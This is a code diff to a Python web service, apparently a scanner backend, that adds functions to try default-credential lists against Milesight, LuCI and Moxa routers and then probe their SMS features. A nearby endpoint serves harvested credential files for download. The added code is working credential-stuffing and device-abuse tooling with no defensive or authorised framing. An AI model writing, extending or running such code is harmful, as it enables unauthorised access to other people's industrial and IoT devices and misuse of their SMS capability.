@@ -2539,6 +2539,51 @@ async def download_wolf_creds(jid: str):
     return StreamingResponse(iter([content]), media_type="text/plain; charset=utf-8",
         headers={"Content-Disposition": f'attachment; filename="wolf_creds_{jid}.txt"'})
 
+
+def _wolf_try_creds(item, timeout=4):
+    from wolf_scanner import CRED_LISTS, login_bcs, login_luci, login_moxa
+    vid = item.get("vendor_id", "")
+    base = item.get("url", "")
+    if not base: return {"tried": 0, "success": None, "note": "no url"}
+    try:
+        if vid == "milesight":
+            for u, p in CRED_LISTS["milesight"]:
+                if login_bcs(base, u, p, timeout): return {"tried": 1, "success": f"{u}/{p}", "note": "bcs"}
+            return {"tried": 1, "success": None, "note": "bcs failed"}
+        if vid == "luci":
+            tried = 0
+            for u, p in CRED_LISTS["luci"]:
+                tried += 1
+                if login_luci(base, u, p, timeout): return {"tried": tried, "success": f"{u}/{p}", "note": "luci"}
+            return {"tried": tried, "success": None, "note": "luci failed"}
+        if vid == "moxa":
+            tried = 0
+            for u, p in CRED_LISTS["moxa"]:
+                tried += 1
+                if login_moxa(base, u, p, timeout): return {"tried": tried, "success": f"{u}/{p}", "note": "moxa"}
+            return {"tried": tried, "success": None, "note": "moxa failed"}
+    except Exception as e:
+        return {"tried": 0, "success": None, "note": "error: " + str(e)[:60]}
+    return {"tried": 0, "success": None, "note": "unknown vendor"}
+
+
+def _wolf_probe_sms(item, timeout=4):
+    from wolf_scanner import sms_bcs, sms_luci, sms_moxa, login_moxa, CRED_LISTS
+    vid = item.get("vendor_id", "")
+    base = item.get("url", "")
+    if not base: return "none"
+    try:
+        if vid == "milesight": return sms_bcs(base, timeout) or "none"
+        if vid == "luci": return sms_luci(base, timeout) or "none"
+        if vid == "moxa":
+            for u, p in CRED_LISTS["moxa"]:
+                sess = login_moxa(base, u, p, timeout)
+                if sess: return sms_moxa(base, sess, timeout) or "none"
+            return "none"
+    except Exception: return "none"
+    return "none"
+
+
 if __name__ == "__main__":
     import uvicorn
     uvicorn.run(app, host="0.0.0.0", port=int(os.getenv("PORT", "8000")))
